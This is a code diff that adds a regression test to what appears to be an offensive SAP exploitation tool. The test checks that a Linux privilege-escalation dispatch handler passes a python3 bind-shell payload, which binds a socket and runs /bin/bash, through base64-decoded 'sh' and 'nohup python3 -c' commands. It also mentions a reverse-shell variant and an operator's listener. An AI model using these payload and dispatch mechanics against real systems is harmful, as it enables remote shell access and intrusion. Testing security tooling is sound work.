@@ -512,6 +512,74 @@ def test_linuxlpe_shell_dispatch_falls_through_when_no_dash_c():
     assert " | base64 -d | sh" in out, out
 
 
+def test_linuxlpe_root_dispatch_reads_long_params_fallback_for_bind_shell():
+    """S4H regression (2026-12-23): the linuxlpe_root dispatch handler
+    must read the python -c argument from BOTH ``params`` and
+    ``long_params`` — SXPG's PARAMS field is capped at 255 bytes, and
+    the bind-shell py_code (~290 chars) ALWAYS rides long_params with
+    params="".  Pre-fix, the handler only read ``params``, so
+    ``_build_linuxlpe_shell_dispatch`` got an empty params_str, fell
+    into the generic `else` branch, and emitted
+    ``nohup python3  </dev/null >/dev/null 2>&1 &`` — a bare
+    interpreter with NO -c argument.  The python process forked,
+    printed nothing, and the operator's listener hung on
+    ``[Errno 61] Connection refused`` forever.
+
+    Reverse-shell was ~221 chars, fit in params, and masked the bug.
+    Lock the extraction chain so both payload shapes survive."""
+    import sapmap_gui
+    import base64
+    import shlex
+
+    # The generator is the ground truth for what the GUI's dispatch
+    # handler receives.
+    payload = sapmap_gui._generate_bind_payload("linux", 4444, "python3")
+
+    # Pin the shape _generate_bind_payload actually produces for bind
+    # shells: params MUST be empty (code overflows 255), long_params
+    # MUST carry the -c <code> arg.  If a future refactor makes the
+    # code fit in params, the dispatch must still work — but we want
+    # this test to fail LOUDLY so the pin is re-examined.
+    assert payload.get("params", "") == "", (
+        f"bind-shell payload unexpectedly fit in params "
+        f"(shape changed?); got params={payload['params']!r}")
+    assert payload.get("long_params", "").startswith("-c "), (
+        f"bind-shell payload must ride long_params with `-c ` prefix; "
+        f"got long_params={payload.get('long_params', '')!r}")
+
+    # Mirror the extraction chain the GUI handler uses (the fix).
+    params_str = (payload.get("params", "")
+                  or payload.get("long_params", ""))
+    assert params_str.startswith("-c "), (
+        "LPE-root handler must fall back to long_params when params "
+        "is empty — else `_build_linuxlpe_shell_dispatch` loses the "
+        "actual payload")
+
+    # End-to-end: the dispatched sh command must decode to a `python3
+    # -c <py_code>` where py_code contains the bind-shell socket code.
+    out = sapmap_gui._build_linuxlpe_shell_dispatch(
+        payload["command"], params_str)
+    b64 = out[len("echo "):out.index(" |")]
+    inner = base64.b64decode(b64).decode()
+
+    assert "nohup python3 -c " in inner, (
+        f"inner payload lost -c argument — this is the S4H "
+        f"regression; got: {inner!r}")
+
+    # Verify the sh-parsed -c argument is the FULL bind-shell code,
+    # not a truncated/mutated fragment.
+    body = inner[1:-1]   # strip outer (...)
+    tokens = shlex.split(body)
+    assert "python3" in tokens and "-c" in tokens, tokens
+    py_code = tokens[tokens.index("-c") + 1]
+    # The bind-shell code characteristic markers (socket bind, listen,
+    # accept, execv('/bin/bash')).
+    assert "s.bind((" in py_code, py_code
+    assert "s.listen(" in py_code, py_code
+    assert "s.accept()" in py_code, py_code
+    assert "/bin/bash" in py_code, py_code
+
+
 def test_copyfail_uses_unique_result_path_per_run():
     """Regression for the S4H stale-result bug.  /tmp has the
     sticky bit on Linux: only the file owner or root can delete
